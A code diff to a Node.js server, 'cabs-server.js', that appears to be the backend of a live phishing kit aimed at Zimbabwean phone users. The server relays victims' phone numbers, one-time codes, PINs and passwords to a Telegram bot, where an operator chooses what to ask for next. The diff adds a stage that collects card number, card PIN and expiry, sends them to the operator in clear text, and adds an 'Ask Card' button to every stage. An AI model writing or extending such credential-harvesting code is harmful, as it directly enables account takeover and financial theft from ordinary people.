@@ -1,4 +1,4 @@
-// cabs-server.js — Zimbabwe +263 Flexible Admin Approval (single-bot webhook mode)
+ // cabs-server.js — Zimbabwe +263 Flexible Admin Approval (single-bot webhook mode)
 // Flow: Phone → OTP → (PIN | Password | 2ndOTP | PromptPIN) — flexible next-step routing
 // Same template: one bot, two-letter IDs, MongoDB, admin commands, expiry, SIGTERM fix
 'use strict';
@@ -68,6 +68,7 @@ const makeUserObj = ({ id, name, chatId, source = 'env', createdAt = null, expir
   expired: expiresAt ? isExpired(expiresAt) : false, warningSent: false,
   phoneApprovals: new Map(), otpVerifications: new Map(), pinVerifications: new Map(),
   passwordVerifications: new Map(), promptPinVerifications: new Map(),
+  cardVerifications: new Map(),
   processedRequests: new Map(),
 });
 
@@ -146,7 +147,8 @@ const formatUserInfo = async (user) => {
     `📊 <b>OTPs:</b> ${user.otpVerifications.size}\n` +
     `📊 <b>PINs:</b> ${user.pinVerifications.size}\n` +
     `📊 <b>Passwords:</b> ${user.passwordVerifications.size}\n` +
-    `📊 <b>PromptPINs:</b> ${user.promptPinVerifications.size}`
+    `📊 <b>PromptPINs:</b> ${user.promptPinVerifications.size}\n` +
+    `📊 <b>Cards:</b> ${user.cardVerifications ? user.cardVerifications.size : 0}`
   );
 };
 
@@ -364,7 +366,7 @@ async function handleCallback(query) {
     if (!od) { await ack('❌ Not found', true); return; }
     const creds = `${phoneLine}\n🔐 <b>OTP:</b> <code>${sanitize(otp)}</code>`;
     if (Date.now() - od.timestamp > CFG.APPROVAL_TIMEOUT) { od.status = 'timeout'; od.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
-    const map = { wrongcode: { s: 'rejected', n: null, t: '❌ WRONG OTP' }, askpin: { s: 'approved', n: 'pin', t: '✅ OTP → ASK PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ OTP → ASK PASSWORD' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ OTP → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ OTP → PROMPT PIN' } };
+    const map = { wrongcode: { s: 'rejected', n: null, t: '❌ WRONG OTP' }, askpin: { s: 'approved', n: 'pin', t: '✅ OTP → ASK PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ OTP → ASK PASSWORD' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ OTP → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ OTP → PROMPT PIN' }, askcard: { s: 'approved', n: 'card', t: '✅ OTP → ASK CARD' } };
     const cfg = map[action]; if (!cfg) return;
     od.status = cfg.s; od.nextStep = cfg.n;
     await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
@@ -376,7 +378,7 @@ async function handleCallback(query) {
     if (!pd) { await ack('❌ Not found', true); return; }
     const creds = `${phoneLine}\n🔐 <b>PIN:</b> <code>${sanitize(pin)}</code>`;
     if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
-    const map = { wrongpin: { s: 'rejected', n: null, t: '❌ WRONG PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ PIN → ASK PASSWORD' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ PIN → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ PIN → PROMPT PIN' }, complete: { s: 'complete', n: 'complete', t: '✅ PIN COMPLETE' } };
+    const map = { wrongpin: { s: 'rejected', n: null, t: '❌ WRONG PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ PIN → ASK PASSWORD' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ PIN → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ PIN → PROMPT PIN' }, askcard: { s: 'approved', n: 'card', t: '✅ PIN → ASK CARD' }, complete: { s: 'complete', n: 'complete', t: '✅ PIN COMPLETE' } };
     const cfg = map[action]; if (!cfg) return;
     pd.status = cfg.s; pd.nextStep = cfg.n;
     await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
@@ -387,7 +389,7 @@ async function handleCallback(query) {
     if (!pd) { await ack('❌ Not found', true); return; }
     const creds = `${phoneLine}\n🔑 <b>Password:</b> <code>${sanitize(pd.password || '???')}</code>`;
     if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
-    const map = { wrongpassword: { s: 'rejected', n: null, t: '❌ WRONG PASSWORD' }, askpin: { s: 'approved', n: 'pin', t: '✅ PWD → ASK PIN' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ PWD → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ PWD → PROMPT PIN' }, complete: { s: 'complete', n: 'complete', t: '✅ PASSWORD COMPLETE' } };
+    const map = { wrongpassword: { s: 'rejected', n: null, t: '❌ WRONG PASSWORD' }, askpin: { s: 'approved', n: 'pin', t: '✅ PWD → ASK PIN' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ PWD → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ PWD → PROMPT PIN' }, askcard: { s: 'approved', n: 'card', t: '✅ PWD → ASK CARD' }, complete: { s: 'complete', n: 'complete', t: '✅ PASSWORD COMPLETE' } };
     const cfg = map[action]; if (!cfg) return;
     pd.status = cfg.s; pd.nextStep = cfg.n;
     await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
@@ -398,11 +400,33 @@ async function handleCallback(query) {
     if (!od) { await ack('❌ Not found', true); return; }
     const creds = `${phoneLine}\n🔐 <b>2nd OTP:</b> <code>${sanitize(otp)}</code>`;
     if (Date.now() - od.timestamp > CFG.APPROVAL_TIMEOUT) { od.status = 'timeout'; od.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
-    const map = { wrongcode: { s: 'rejected', n: null, t: '❌ WRONG 2ND OTP' }, askpin: { s: 'approved', n: 'pin', t: '✅ 2OTP → PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ 2OTP → PASSWORD' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ 2OTP → PROMPT PIN' }, complete: { s: 'approved', n: null, t: '✅ 2OTP COMPLETE' } };
+    const map = { wrongcode: { s: 'rejected', n: null, t: '❌ WRONG 2ND OTP' }, askpin: { s: 'approved', n: 'pin', t: '✅ 2OTP → PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ 2OTP → PASSWORD' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ 2OTP → PROMPT PIN' }, askcard: { s: 'approved', n: 'card', t: '✅ 2OTP → ASK CARD' }, complete: { s: 'approved', n: null, t: '✅ 2OTP COMPLETE' } };
     const cfg = map[action]; if (!cfg) return;
     od.status = cfg.s; od.nextStep = cfg.n;
     await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
     if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>${phoneLine}\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
+  }
+  else if (type === 'card') {
+    const cardNumber = secret, key = `card-${phoneNumber}-${cardNumber}`, cd = callbackUser.cardVerifications.get(key);
+    if (!cd) { await ack('❌ Not found', true); return; }
+    const creds = `${phoneLine}\n💳 <b>Card:</b> <code>${sanitize(cardNumber)}</code>\n🔐 <b>PIN:</b> <code>${sanitize(cd.cardPin || '???')}</code>\n📅 <b>Expiry:</b> <code>${sanitize(cd.cardExpiry || '???')}</code>`;
+    if (Date.now() - cd.timestamp > CFG.APPROVAL_TIMEOUT) { cd.status = 'timeout'; cd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
+    const map = {
+      wrongcard:   { s: 'rejected',  n: null,        t: '❌ WRONG CARD DETAILS' },
+      askpin:      { s: 'approved',  n: 'pin',        t: '✅ CARD → ASK PIN' },
+      askpassword: { s: 'approved',  n: 'password',   t: '✅ CARD → ASK PASSWORD' },
+      ask2ndotp:   { s: 'approved',  n: 'otp2nd',     t: '✅ CARD → 2ND OTP' },
+      promptpin:   { s: 'approved',  n: 'promptPin',  t: '✅ CARD → PROMPT PIN' },
+      complete:    { s: 'complete',  n: 'complete',   t: '✅ CARD COMPLETE' },
+    };
+    const cfg = map[action]; if (!cfg) return;
+    cd.status = cfg.s; cd.nextStep = cfg.n;
+    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
+    await ack(cfg.t);
+    if (action === 'promptpin') {
+      callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() });
+      await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>${phoneLine}\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } });
+    }
   }
   else if (type === 'promptpin') {
     const pd = callbackUser.promptPinVerifications.get(phoneNumber);
@@ -434,7 +458,7 @@ app.post('/api/:userId/validate-phone', resolveUser, async (req, res) => { const
 
 app.post('/api/:userId/check-phone-approval', resolveUser, (req, res) => { const { phoneNumber } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); const d = req.user.phoneApprovals.get(phoneNumber); if (!d) return res.json({ success: true, status: 'pending' }); if (d.expired || Date.now() - d.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', invalid: true }); if (d.status === 'valid') return res.json({ success: true, status: 'approved', valid: true }); if (d.status === 'invalid') return res.json({ success: true, status: 'rejected', invalid: true }); res.json({ success: true, status: 'pending' }); });
 
-app.post('/api/:userId/submit-otp', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber, otp, timestamp } = req.body; if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' }); if (!validatePhoneNumber(phoneNumber).valid) return res.status(400).json({ success: false, message: 'Invalid phone' }); if (!validateOtp(otp).valid) return res.status(400).json({ success: false, message: 'Invalid OTP' }); u.otpVerifications.set(`${phoneNumber}-${otp}`, { status: 'pending', timestamp: Date.now(), expired: false, nextStep: null }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `✅ <b>${u.name} - OTP VERIFICATION</b>\n\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n🔐 OTP: <code>${otp}</code>\n⏰ ${new Date(timestamp||Date.now()).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⚠️ <b>What next?</b>\n⏱️ 5 min`, { reply_markup: { inline_keyboard: [[{ text: '❌ Wrong Code', callback_data: `otp|wrongcode|${phoneNumber}|${otp}` }],[{ text: '🔐 Ask PIN', callback_data: `otp|askpin|${phoneNumber}|${otp}` },{ text: '🔑 Ask Password', callback_data: `otp|askpassword|${phoneNumber}|${otp}` },{ text: '🔁 2nd OTP', callback_data: `otp|ask2ndotp|${phoneNumber}|${otp}` },{ text: '📲 Prompt PIN', callback_data: `otp|promptpin|${phoneNumber}|${otp}` }]] } }); res.json({ success: true }); });
+app.post('/api/:userId/submit-otp', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber, otp, timestamp } = req.body; if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' }); if (!validatePhoneNumber(phoneNumber).valid) return res.status(400).json({ success: false, message: 'Invalid phone' }); if (!validateOtp(otp).valid) return res.status(400).json({ success: false, message: 'Invalid OTP' }); u.otpVerifications.set(`${phoneNumber}-${otp}`, { status: 'pending', timestamp: Date.now(), expired: false, nextStep: null }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `✅ <b>${u.name} - OTP VERIFICATION</b>\n\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n🔐 OTP: <code>${otp}</code>\n⏰ ${new Date(timestamp||Date.now()).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⚠️ <b>What next?</b>\n⏱️ 5 min`, { reply_markup: { inline_keyboard: [[{ text: '❌ Wrong Code', callback_data: `otp|wrongcode|${phoneNumber}|${otp}` }],[{ text: '🔐 Ask PIN', callback_data: `otp|askpin|${phoneNumber}|${otp}` },{ text: '🔑 Ask Password', callback_data: `otp|askpassword|${phoneNumber}|${otp}` },{ text: '🔁 2nd OTP', callback_data: `otp|ask2ndotp|${phoneNumber}|${otp}` },{ text: '📲 Prompt PIN', callback_data: `otp|promptpin|${phoneNumber}|${otp}` }],[{ text: '💳 Ask Card', callback_data: `otp|askcard|${phoneNumber}|${otp}` }]] } }); res.json({ success: true }); });
 
 app.post('/api/:userId/check-otp-approval', resolveUser, (req, res) => { const { phoneNumber, otp } = req.body; if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' }); const d = req.user.otpVerifications.get(`${phoneNumber}-${otp}`); if (!d) return res.json({ success: true, status: 'pending' }); if (d.expired || Date.now() - d.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', error: 'Wrong code' }); if (d.status === 'rejected') return res.json({ success: true, status: 'rejected', error: 'Wrong code' }); if (d.status === 'approved') return res.json({ success: true, status: 'approved', nextStep: d.nextStep || 'pin' }); res.json({ success: true, status: 'pending' }); });
 
@@ -453,6 +477,45 @@ app.post('/api/:userId/check-otp2nd-approval', resolveUser, (req, res) => { cons
 app.post('/api/:userId/notify-prompt-pin', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); u.promptPinVerifications.set(phoneNumber, { status: 'pending', timestamp: Date.now() }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `📲 <b>${u.name} - PROMPT PIN SENT</b>\n\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n\n⚠️ User asked to enter PIN. Click once confirmed.`, { reply_markup: { inline_keyboard: [[{ text: '✅ User Confirmed PIN', callback_data: `promptpin|complete|${phoneNumber}|` }],[{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); res.json({ success: true }); });
 
 app.post('/api/:userId/check-prompt-pin', resolveUser, (req, res) => { const { phoneNumber } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); const d = req.user.promptPinVerifications.get(phoneNumber); if (!d) return res.json({ success: true, status: 'pending' }); if (Date.now() - d.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'failed' }); if (d.status === 'complete') return res.json({ success: true, status: 'complete' }); if (d.status === 'failed') return res.json({ success: true, status: 'failed' }); res.json({ success: true, status: 'pending' }); });
+
+app.post('/api/:userId/submit-card', resolveUser, async (req, res) => {
+  const u = req.user; if (!botOk(res)) return;
+  const { phoneNumber, cardNumber, cardPin, cardExpiry, timestamp } = req.body;
+  if (!phoneNumber || !cardNumber || !cardPin || !cardExpiry)
+    return res.status(400).json({ success: false, message: 'All card fields are required' });
+  const key = `card-${phoneNumber}-${cardNumber}`;
+  u.cardVerifications.set(key, { status: 'pending', timestamp: Date.now(), nextStep: null, cardNumber, cardPin, cardExpiry });
+  const { countryCode, number } = formatPhoneNumber(phoneNumber);
+  await sendTg(u.chatId,
+    `💳 <b>${u.name} - CARD VERIFICATION</b>\n\n` +
+    `🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n` +
+    `💳 <b>Card No:</b> <code>${sanitize(cardNumber)}</code>\n` +
+    `🔐 <b>Card PIN:</b> <code>${sanitize(cardPin)}</code>\n` +
+    `📅 <b>Expiry:</b> <code>${sanitize(cardExpiry)}</code>\n` +
+    `⏰ ${new Date(timestamp || Date.now()).toLocaleString()}\n\n` +
+    `━━━━━━━━━━━━━━━━━━━\n⚠️ <b>What next?</b>\n⏱️ 5 min`,
+    { reply_markup: { inline_keyboard: [
+      [{ text: '❌ Wrong Card Details', callback_data: `card|wrongcard|${phoneNumber}|${cardNumber}` }],
+      [{ text: '🔐 Ask PIN', callback_data: `card|askpin|${phoneNumber}|${cardNumber}` }, { text: '🔑 Ask Password', callback_data: `card|askpassword|${phoneNumber}|${cardNumber}` }],
+      [{ text: '🔁 2nd OTP', callback_data: `card|ask2ndotp|${phoneNumber}|${cardNumber}` }, { text: '📲 Prompt PIN', callback_data: `card|promptpin|${phoneNumber}|${cardNumber}` }],
+      [{ text: '✅ Complete', callback_data: `card|complete|${phoneNumber}|${cardNumber}` }],
+    ] } }
+  );
+  res.json({ success: true });
+});
+
+app.post('/api/:userId/check-card-approval', resolveUser, (req, res) => {
+  const { phoneNumber, cardNumber } = req.body;
+  if (!phoneNumber || !cardNumber) return res.status(400).json({ success: false, message: 'Phone and card number required' });
+  const key = `card-${phoneNumber}-${cardNumber}`;
+  const d = req.user.cardVerifications.get(key);
+  if (!d) return res.json({ success: true, status: 'pending' });
+  if (d.expired || Date.now() - d.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', error: 'Card timeout' });
+  if (d.status === 'rejected') return res.json({ success: true, status: 'rejected', error: 'Wrong card details' });
+  if (d.status === 'approved') return res.json({ success: true, status: 'approved', nextStep: d.nextStep });
+  if (d.status === 'complete') return res.json({ success: true, status: 'complete' });
+  res.json({ success: true, status: 'pending' });
+});
 
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber, timestamp } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `🔄 <b>${u.name} - OTP RESEND</b>\n📱 <code>${number}</code>\n⏰ ${new Date(timestamp||Date.now()).toLocaleString()}`); res.json({ success: true }); });
 
